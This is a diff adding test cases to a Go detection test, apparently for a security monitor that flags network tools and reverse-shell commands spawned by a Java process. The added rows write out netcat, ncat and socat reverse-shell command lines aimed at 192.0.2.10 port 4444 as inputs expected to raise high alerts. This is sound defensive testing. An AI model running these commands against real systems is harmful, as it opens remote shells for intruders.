@@ -240,6 +240,20 @@ func TestJavaChildVerdict(t *testing.T) {
 		{"/usr/bin/nc.openbsd", nil, alert.High, "tool:nc", "network tool nc.openbsd"},
 		{"/usr/bin/ncat", []string{"ncat", "192.0.2.10", "4444", "-e", "/bin/sh"}, alert.High, "payload", "netcat runs a program"},
 		{"/usr/bin/socat", []string{"socat", "tcp:192.0.2.10:4444", "exec:bash"}, alert.High, "payload", "socat runs a program"},
+		{"/usr/bin/socat", []string{"socat", "tcp:192.0.2.10:4444", "SYSTEM:bash"}, alert.High, "payload", "socat runs a program"},
+		// -c runs a command in ncat and netcat-traditional, and an e or c in
+		// an option cluster takes the next word unless a value option comes
+		// first: -nlvpe gives -p the value e.
+		{"/bin/sh", []string{"sh", "-c", "nc -c /bin/sh 192.0.2.10 4444"}, alert.High, "payload", "netcat runs a program"},
+		{"/usr/bin/ncat", []string{"ncat", "192.0.2.10", "4444", "-c", "sh"}, alert.High, "payload", "netcat runs a program"},
+		{"/usr/bin/ncat", []string{"ncat", "192.0.2.10", "4444", "--lua-exec=x.lua"}, alert.High, "payload", "netcat runs a program"},
+		{"/usr/bin/nc.traditional", []string{"nc", "-nve", "/bin/sh", "192.0.2.10", "4444"}, alert.High, "payload", "netcat runs a program"},
+		{"/bin/sh", []string{"sh", "-c", "nc -nvc/bin/sh 192.0.2.10 4444"}, alert.High, "payload", "netcat runs a program"},
+		{"/bin/sh", []string{"sh", "-c", "nc -lvnp 4444 -e /bin/sh"}, alert.High, "payload", "netcat runs a program"},
+		{"/usr/bin/nc", []string{"nc", "-nlvpe", "4444"}, alert.High, "tool:nc", "network tool nc"},
+		{"/usr/bin/nc", []string{"nc", "-C", "192.0.2.10", "25"}, alert.High, "tool:nc", "network tool nc"},
+		{"/usr/bin/nc", []string{"nc", "-Xconnect", "-xproxy.example:3128", "192.0.2.10", "80"}, alert.High, "tool:nc", "network tool nc"},
+		{"/usr/bin/nc", []string{"nc", "-zvw5", "192.0.2.10", "22"}, alert.High, "tool:nc", "network tool nc"},
 		{"/usr/bin/wget2", nil, alert.High, "tool:wget", "network tool wget2"},
 		{"/usr/bin/telnet.netkit", nil, alert.High, "tool:telnet", "network tool telnet.netkit"},
 		{"/usr/bin/tftp", nil, alert.High, "tool:tftp", "network tool tftp"},
